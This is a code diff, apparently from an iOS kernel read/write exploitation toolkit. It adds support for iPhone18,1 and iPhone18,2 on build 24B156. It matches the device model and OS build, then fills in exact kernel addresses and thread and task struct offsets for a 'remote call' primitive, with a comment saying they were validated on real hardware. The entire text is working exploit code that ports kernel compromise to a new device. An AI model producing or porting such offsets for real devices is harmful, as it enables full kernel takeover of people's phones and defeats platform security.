@@ -208,6 +208,7 @@ typedef enum {
     KRWDuoRemoteCallTargetUnsupported = 0,
     KRWDuoRemoteCallTarget24A94425,
     KRWDuoRemoteCallTarget24A446,
+    KRWDuoRemoteCallTarget24B156H18,
 } KRWDuoRemoteCallTarget;
 
 static inline int KRWDuoSystemValueEquals(const char *name,
@@ -234,6 +235,11 @@ static inline KRWDuoRemoteCallTarget KRWDuoRemoteCallCurrentTarget(void)
         } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone19,2") &&
                    KRWDuoSystemValueEquals("kern.osversion", "24A446")) {
             target = KRWDuoRemoteCallTarget24A446;
+        } else if ((KRWDuoSystemValueEquals("hw.machine", "iPhone18,1") ||
+                    KRWDuoSystemValueEquals("hw.machine", "iPhone18,2")) &&
+                   KRWDuoSystemValueEquals("kern.osversion", "24B156")) {
+            // iPhone 17 Pro / 17 Pro Max on 24B156 share one kernelcache.
+            target = KRWDuoRemoteCallTarget24B156H18;
         } else {
             target = KRWDuoRemoteCallTargetUnsupported;
         }
@@ -256,6 +262,36 @@ KRWDuoRemoteCallOffsetsForCurrentTarget(void)
             offsets.allproc = UINT64_C(0xfffffe000b7c8840);
             offsets.pid_hash_descriptor = UINT64_C(0xfffffe000b87f948);
             offsets.platform_task_policy = UINT64_C(0xfffffe0007ee4d88);
+        });
+        return &offsets;
+    }
+    if (target == KRWDuoRemoteCallTarget24B156H18) {
+        static dispatch_once_t once;
+        static KRWDuoRemoteCallOffsets offsets;
+        dispatch_once(&once, ^{
+            // Exact-build H18 layout, checked against the shared
+            // iPhone18,1 / iPhone18,2 24B156 kernelcache and validated on
+            // physical iPhone18,2 hardware by Terminus PR #8.
+            offsets = kKRWDuoRemoteCallOffsets24A94425;
+            offsets.allproc = UINT64_C(0xfffffe000b7f4940);
+            offsets.pid_hash_descriptor = UINT64_C(0xfffffe000b8ab7f8);
+            offsets.platform_task_policy = UINT64_C(0xfffffe0007eb1600);
+            // shared_region_update_task stores the 32-bit slide at +0x640
+            // on this build; the inherited +0x644 reads zero.
+            offsets.task_shared_region_slide = 0x640;
+            offsets.thread_control_port = 0x458;
+            offsets.thread_t_tro = 0x420;
+            offsets.thread_task_threads = 0x410;
+            offsets.thread_mutex_lck_mtx_data = 0x448;
+            offsets.thread_ctid = 0x4f8;
+            offsets.thread_ipc_active = 0x43b;
+            offsets.thread_ast = 0x43c;
+            offsets.thread_size = 0x5e0;
+            offsets.thread_zone_element_size = 0x7e0;
+            offsets.thread_mach_exc_os_reason = 0x3c0;
+            offsets.thread_mach_exc_type = 0x3c4;
+            offsets.thread_mach_exc_code = 0x3c8;
+            offsets.thread_mach_exc_subcode = 0x3d0;
         });
         return &offsets;
     }
